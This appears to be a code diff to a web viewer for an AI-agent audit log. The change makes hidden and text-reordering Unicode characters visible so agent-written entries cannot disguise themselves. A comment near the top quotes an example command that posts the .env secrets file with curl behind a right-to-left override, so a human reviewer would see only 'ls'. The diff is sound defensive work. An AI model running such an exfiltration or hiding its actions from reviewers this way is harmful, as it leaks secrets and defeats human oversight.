@@ -1,5 +1,6 @@
 // boundkeep web: the read-only audit log viewer (spec §11 "Web 日志查看器", revision 65).
-// Every string from the log reaches the page through textContent or a text node, never as HTML.
+// Every string from the log reaches the page through text nodes, never as HTML, and with the
+// characters that are invisible or reorder the text spelled out (revision 66, see textNodes).
 "use strict";
 
 (function () {
@@ -9,29 +10,69 @@
     matching: null, shown: 0, skipped: 0, opener: null,
   };
 
+  // Spec §11 "看不见的字符" (revision 66): the characters Python's str.isprintable() rejects, as
+  // boundkeep log does: Unicode Cc, Cf, Cs, Co, Cn, Zl, Zp, and every Zs but the ASCII space. The
+  // agent writes most of the log, and one U+202E would show "ls <U+202E>; curl -d @.env …" as
+  // "ls" and a comment. Line feed and tab stay: they lay text out, they do not reorder it.
+  const HIDDEN = /(?![\n\t ])[\p{C}\p{Z}]/gu;
+
+  function spelled(ch) {
+    return "⟨U+" + ch.codePointAt(0).toString(16).toUpperCase().padStart(4, "0") + "⟩";
+  }
+
+  // for attributes (title): the text with each hidden character spelled out
+  function plain(value) {
+    return String(value).replace(HIDDEN, spelled);
+  }
+
+  // for content: text nodes, and each hidden character spelled out in its own marked span
+  function textNodes(value) {
+    const text = String(value);
+    const out = document.createDocumentFragment();
+    let at = 0;
+    for (const match of text.matchAll(HIDDEN)) {
+      if (match.index > at) out.append(document.createTextNode(text.slice(at, match.index)));
+      const mark = document.createElement("span");
+      mark.className = "hidden-char";
+      mark.textContent = spelled(match[0]);
+      out.append(mark);
+      at = match.index + match[0].length;
+    }
+    if (at < text.length) out.append(document.createTextNode(text.slice(at)));
+    return out;
+  }
+
+  // a field of a record written by hand or by another program may hold any JSON type (X1 MW-4)
+  function asText(value, separator) {
+    if (value === undefined || value === null) return null;
+    if (Array.isArray(value)) return value.map((item) => asText(item, separator) ?? "").join(separator);
+    if (typeof value === "object") return JSON.stringify(value);
+    return String(value);
+  }
+
   function el(tag, props, ...children) {
     const node = document.createElement(tag);
     if (props) {
       for (const [key, value] of Object.entries(props)) {
         if (value === undefined || value === null) continue;
-        if (key === "text") node.textContent = String(value);
+        if (key === "text") node.append(textNodes(value));
         else if (key === "className") node.className = value;
-        else if (key === "title") node.title = String(value);
+        else if (key === "title") node.title = plain(value);
         else if (key === "tabIndex") node.tabIndex = value;
-        else if (key.startsWith("aria") || key === "role") node.setAttribute(key.replace(/[A-Z]/g, (c) => "-" + c.toLowerCase()), String(value));
+        else if (key.startsWith("aria") || key === "role") node.setAttribute(key.replace(/[A-Z]/g, (c) => "-" + c.toLowerCase()), plain(value));
         else node[key] = value;
       }
     }
     for (const child of children) {
       if (child === null || child === undefined) continue;
-      node.append(child instanceof Node ? child : document.createTextNode(String(child)));
+      node.append(child instanceof Node ? child : textNodes(child));
     }
     return node;
   }
 
   function setStatus(text, error) {
     const status = $("status");
-    status.textContent = text || "";
+    status.replaceChildren(textNodes(text || ""));
     status.classList.toggle("error", Boolean(error));
   }
 
@@ -83,7 +124,7 @@
 
   function decidedCell(r) {
     const cell = el("td", { text: r.decided_by || "" });
-    if (r.rules && r.rules.length) cell.append(el("div", { className: "muted", text: r.rules.join(", ") }));
+    if (Array.isArray(r.rules) && r.rules.length) cell.append(el("div", { className: "muted", text: asText(r.rules, ", ") }));
     if (r.llm && r.llm.sent) {
       const parts = ["LLM: " + (r.llm.outcome || "")];
       if (r.llm.model_verdict) parts.push(r.llm.model_verdict);
@@ -187,7 +228,7 @@
   async function loadTimeline(session) {
     state.session = session;
     const data = await api("/api/timeline", new URLSearchParams({ session }));
-    $("timeline-title").textContent = "Timeline of " + session;
+    $("timeline-title").replaceChildren("Timeline of ", textNodes(session));
     const list = $("timeline");
     list.replaceChildren();
     if (data.shown < data.events) list.append(el("li", { className: "muted", text: "Showing the last " + data.shown + " of " + data.events + " events." }));
@@ -251,13 +292,13 @@
     fields.replaceChildren();
     const llm = record.llm || {};
     const target = record.target && typeof record.target === "object"
-      ? Object.entries(record.target).map(([k, v]) => k + "=" + v).join("\n") : null;
+      ? Object.entries(record.target).map(([k, v]) => k + "=" + asText(v, ", ")).join("\n") : asText(record.target);
     const rows = [
       ["Time", when(record.ts)], ["Session", record.session_id], ["Event", record.event],
       ["Tool", record.tool_name], ["Command", record.command], ["Target", target],
       ["Decision", record.decision], ["Would be", record.would_be], ["Decided by", record.decided_by],
-      ["Layer", data.layer], ["Rules", (record.rules || []).join(", ")], ["Reason", record.reason],
-      ["Gray reasons", (record.gray_reasons || []).join("\n")],
+      ["Layer", data.layer], ["Rules", asText(record.rules, ", ")], ["Reason", record.reason],
+      ["Gray reasons", asText(record.gray_reasons, "\n")],
       ["Taint", record.taint ? JSON.stringify(record.taint) : null],
       ["LLM outcome", llm.outcome], ["LLM verdict", llm.model_verdict],
       ["LLM risk", llm.risk], ["LLM reasoning", llm.reasoning], ["LLM reason for the user", llm.reason_for_user],
@@ -265,9 +306,10 @@
     ];
     for (const [term, value] of rows) {
       if (value === undefined || value === null || value === "") continue;
-      fields.append(el("dt", { text: term }), el("dd", { text: value }));
+      fields.append(el("dt", { text: term }), el("dd", { text: asText(value, ", ") }));
     }
-    $("detail-json").textContent = JSON.stringify(record, null, 2);
+    // JSON.stringify leaves the hidden characters as they are: spell them out here too
+    $("detail-json").replaceChildren(textNodes(JSON.stringify(record, null, 2)));
     if ($("detail").hidden) state.opener = document.activeElement;  // where focus goes back to
     $("detail").hidden = false;
     $("detail-close").focus();
